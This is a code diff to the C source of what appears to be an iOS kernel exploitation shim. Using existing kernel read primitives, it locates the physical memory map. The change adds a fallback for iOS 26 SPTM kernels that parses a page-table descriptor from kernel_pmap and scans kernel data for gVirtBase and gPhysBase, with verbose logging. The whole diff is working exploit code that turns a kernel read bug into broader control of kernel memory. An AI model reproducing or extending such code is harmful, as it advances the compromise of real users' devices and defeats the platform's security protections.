@@ -68,7 +68,7 @@ void snow_log(const char *fmt, ...) {
 
 uint64_t shim_kread64(uint64_t kva) {
     if (!gPrimitives.kreadbuf) return 0;
-    if (kva < 0xfffffff000000000ULL && kva != 0) return 0;
+    if (kva < 0xffffffc000000000ULL && kva != 0) return 0;
     uint64_t val = 0;
     gPrimitives.kreadbuf(kva, &val, 8);
     return val;
@@ -118,25 +118,18 @@ static int discover_physmap(void) {
     }
     snow_log("[shim] kernel_pmap = %llx", (unsigned long long)kpmap_ptr);
 
-    /* Scan pmap struct — iOS 26 SPTM reorganized the layout.
-     * We look for a pair (tte KVA, ttep PA) where:
-     *   - tte >= 0xfffffff000000000  (kernel VA)
-     *   - ttep is a DRAM PA (0x100000000..0x800000000 range)
-     *   - tte > ttep  (physmap offset is positive)
-     *   - the pair is within 64 bytes of each other */
     #define PMAP_SCAN_SLOTS 32
     uint64_t vals[PMAP_SCAN_SLOTS];
-
     snow_log("[shim] pmap struct dump (first 0x100 bytes):");
     for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
         vals[i] = shim_kread64(kpmap_ptr + (uint64_t)i * 8);
         snow_log("[shim]   +0x%02x = %016llx", i * 8, (unsigned long long)vals[i]);
     }
 
+    /* ---- Strategy 1: tte/ttep KVA-PA pair (pre-SPTM kernels) ---- */
     #define IS_KVA(x)  ((x) >= 0xfffffff000000000ULL)
-    #define IS_DRAM(x) ((x) >= 0x100000000ULL && (x) < 0x800000000ULL)
+    #define IS_DRAM_WIDE(x) ((x) >= 0x100000000ULL && (x) < 0x20000000000ULL)
 
-    /* Search: tte at slot i, ttep at slot j (|i-j| <= 4) */
     for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
         if (!IS_KVA(vals[i])) continue;
         uint64_t tte = vals[i];
@@ -144,32 +137,127 @@ static int discover_physmap(void) {
         int jmax = (i + 5 < PMAP_SCAN_SLOTS) ? i + 5 : PMAP_SCAN_SLOTS;
         for (int j = jmin; j < jmax; j++) {
             if (j == i) continue;
-            if (!IS_DRAM(vals[j])) continue;
+            if (!IS_DRAM_WIDE(vals[j])) continue;
             uint64_t ttep = vals[j];
             if (tte <= ttep) continue;
             uint64_t offset = tte - ttep;
-            /* Sanity: physmap offset should be 0xfffffff000000000 ± reasonable delta */
-            if (offset < 0xffffffee00000000ULL) continue;
-
-            snow_log("[shim] FOUND: tte=%llx (+0x%x) ttep=%llx (+0x%x)",
-                     (unsigned long long)tte, i * 8,
-                     (unsigned long long)ttep, j * 8);
+            if (offset < 0xffffffc000000000ULL) continue;
+            snow_log("[shim] PAIR: tte=%llx ttep=%llx offset=%llx",
+                     (unsigned long long)tte, (unsigned long long)ttep,
+                     (unsigned long long)offset);
             g_physmap_offset = offset;
             g_kernel_ttep = ttep;
-            snow_log("[shim] physmap_offset = %llx", (unsigned long long)offset);
-
-            /* Verify round-trip */
             uint64_t verify = shim_kread64(ttep + offset);
-            snow_log("[shim] verify: kread64(phystokv(ttep)) = %llx",
-                     (unsigned long long)verify);
+            snow_log("[shim] verify: %llx", (unsigned long long)verify);
             return 0;
         }
     }
+    snow_log("[shim] no tte/ttep pair — trying SPTM strategy");
 
-    snow_log("[shim] FAIL: no tte/ttep pair found in pmap struct");
-    return -1;
+    /* ---- Strategy 2: iOS 26 SPTM ----
+     * pmap struct no longer contains tte KVA. The page table PA is
+     * embedded in a PTE descriptor at +0x00 (bits [1:0]=0b11, PA in [47:12]).
+     * We extract ttep, then scan kernel DATA for gVirtBase/gPhysBase
+     * to compute physmap_offset. */
+
+    uint64_t pte0 = vals[0];
+    if ((pte0 & 3) != 3) {
+        snow_log("[shim] FAIL: pmap[+0x00] not a valid PTE (0x%llx)",
+                 (unsigned long long)pte0);
+        return -1;
+    }
+    uint64_t ttep_pa = pte0 & 0x0000FFFFFFFFF000ULL;
+    g_kernel_ttep = ttep_pa;
+    snow_log("[shim] ttep_pa = %llx (from PTE descriptor)", (unsigned long long)ttep_pa);
+
+    /* Determine DRAM base from ttep PA range */
+    uint64_t dram_base;
+    if (ttep_pa >= 0x10000000000ULL && ttep_pa < 0x10800000000ULL)
+        dram_base = 0x10000000000ULL;
+    else if (ttep_pa >= 0x800000000ULL && ttep_pa < 0x1000000000ULL)
+        dram_base = 0x800000000ULL;
+    else
+        dram_base = ttep_pa & ~0x3FFFFFFFULL;
+
+    uint64_t ttep_off = ttep_pa - dram_base;
+    snow_log("[shim] dram_base = %llx, ttep_off = %llx",
+             (unsigned long long)dram_base, (unsigned long long)ttep_off);
+
+    /* Scan kernel DATA for gVirtBase / gPhysBase globals.
+     * These are arm64 boot globals set by iBoot, typically within
+     * a few MB of kernel_pmap in the __DATA segment. */
+    uint64_t sym = KSYM_KERNEL_PMAP + g_kernel_slide_ext;
+    uint64_t slo = (sym & ~7ULL) - 0x100000;
+    uint64_t shi = (sym & ~7ULL) + 0x100000;
+
+    snow_log("[shim] scanning %llx..%llx for gVirtBase/gPhysBase",
+             (unsigned long long)slo, (unsigned long long)shi);
+
+    uint64_t best_virt = 0, best_phys = 0;
+    int candidates = 0;
+    int progress = 0;
+
+    for (uint64_t a = slo; a < shi; a += 8) {
+        progress++;
+        if ((progress & 0x7FFF) == 0)
+            snow_log("[shim] scan progress: %d / %d",
+                     progress, (int)((shi - slo) / 8));
+
+        uint64_t v = shim_kread64(a);
+
+        /* gVirtBase candidate: physmap VA base (kernel upper half) */
+        if (v < 0xFFFFFFE000000000ULL || v > 0xFFFFFFF800000000ULL) continue;
+        if ((v & 0xFFF) != 0) continue;
+
+        /* Look ±8 slots for gPhysBase */
+        for (int d = -8; d <= 8; d++) {
+            if (d == 0) continue;
+            uint64_t nv = shim_kread64(a + d * 8);
+            if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
+            if ((nv & 0xFFF) != 0) continue;
+
+            uint64_t off = v - nv;
+            uint64_t test_kva = ttep_pa + off;
+            if (test_kva < 0xFFFFFFE000000000ULL) continue;
+            if (test_kva > 0xFFFFFFF800000000ULL) continue;
+
+            snow_log("[shim] candidate #%d: gVirt=%llx gPhys=%llx off=%llx",
+                     candidates, (unsigned long long)v,
+                     (unsigned long long)nv, (unsigned long long)off);
+            snow_log("[shim]   phystokv(ttep) = %llx",
+                     (unsigned long long)test_kva);
+            candidates++;
+
+            if (!best_virt) {
+                best_virt = v;
+                best_phys = nv;
+            }
+        }
+    }
+
+    if (!best_virt) {
+        snow_log("[shim] FAIL: gVirtBase/gPhysBase not found (%d scanned)",
+                 progress);
+        return -1;
+    }
+
+    g_physmap_offset = best_virt - best_phys;
+    snow_log("[shim] gVirtBase=%llx gPhysBase=%llx",
+             (unsigned long long)best_virt, (unsigned long long)best_phys);
+    snow_log("[shim] physmap_offset = %llx", (unsigned long long)g_physmap_offset);
+
+    /* Verify by reading page table through physmap */
+    uint64_t vk = ttep_pa + g_physmap_offset;
+    snow_log("[shim] verify: phystokv(ttep) = %llx", (unsigned long long)vk);
+    for (int i = 0; i < 4; i++) {
+        uint64_t pte = shim_kread64(vk + (uint64_t)i * 8);
+        snow_log("[shim]   PT[%d] = %016llx", i, (unsigned long long)pte);
+    }
+
+    return 0;
+
     #undef IS_KVA
-    #undef IS_DRAM
+    #undef IS_DRAM_WIDE
     #undef PMAP_SCAN_SLOTS
 }
 
